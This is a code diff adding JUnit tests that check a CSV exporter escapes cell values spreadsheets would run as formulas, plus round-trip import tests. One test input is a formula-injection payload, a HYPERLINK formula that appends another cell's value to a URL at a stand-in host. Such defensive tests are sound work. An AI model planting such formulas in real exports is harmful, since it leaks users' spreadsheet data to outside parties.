@@ -8,6 +8,8 @@ import java.util.List;
 
 import org.junit.jupiter.api.DisplayName;
 import org.junit.jupiter.api.Test;
+import org.junit.jupiter.params.ParameterizedTest;
+import org.junit.jupiter.params.provider.ValueSource;
 
 class GroupCsvWriterTest {
 
@@ -49,6 +51,44 @@ class GroupCsvWriterTest {
   void missingEmailIsEmpty() {
     // Act + Assert
     assertTrue(write(new GroupCsvWriter.Row(3, 50001L, "Ana", null)).endsWith("\r\n3,50001,Ana,\r\n"));
+  }
+
+  // what Excel and LibreOffice run as a formula when the cell starts with it
+  @ParameterizedTest(name = "{0}")
+  @ValueSource(strings = { "=1+1", "+351 Ana", "-Ana", "@SUM(A1)", "\tAna", "\rAna",
+      "=HYPERLINK(\"https://example.com/?\"&A2, \"Open\")" })
+  @DisplayName("A name a spreadsheet would run as a formula gets a ' in front, so it shows as text")
+  void escapesFormulas(String name) {
+    // Act
+    byte[] file = writer.write(List.of(new GroupCsvWriter.Row(1, 50001L, name, "50001@students.studymatch.com")));
+
+    // Assert
+    CsvFiles.Line line = CsvFiles.read(file, GroupCsvWriter.COLUMNS).getFirst();
+    assertEquals("'" + name, CsvFiles.value(line.record(), "name"));
+  }
+
+  @Test
+  @DisplayName("A name with those characters further in, and the numbers, stay as they are")
+  void leavesOtherCellsAlone() {
+    // Act
+    String csv = write(new GroupCsvWriter.Row(1, 50001L, "Ana Silva-Costa = 1", "50001@students.studymatch.com"));
+
+    // Assert
+    assertTrue(csv.endsWith("\r\n1,50001,Ana Silva-Costa = 1,50001@students.studymatch.com\r\n"));
+  }
+
+  @Test
+  @DisplayName("An export with a name like =1+1 still imports back into the same groups")
+  void escapedExportImportsBack() {
+    // Arrange
+    byte[] file = writer.write(List.of(new GroupCsvWriter.Row(1, 50001L, "=1+1", "50001@students.studymatch.com"),
+        new GroupCsvWriter.Row(2, 50002L, "-Rui", "50002@students.studymatch.com")));
+
+    // Act
+    List<GroupCsvReader.Row> rows = new GroupCsvReader().read(file);
+
+    // Assert
+    assertEquals(List.of(new GroupCsvReader.Row(2, 1, 50001L), new GroupCsvReader.Row(3, 2, 50002L)), rows);
   }
 
   @Test
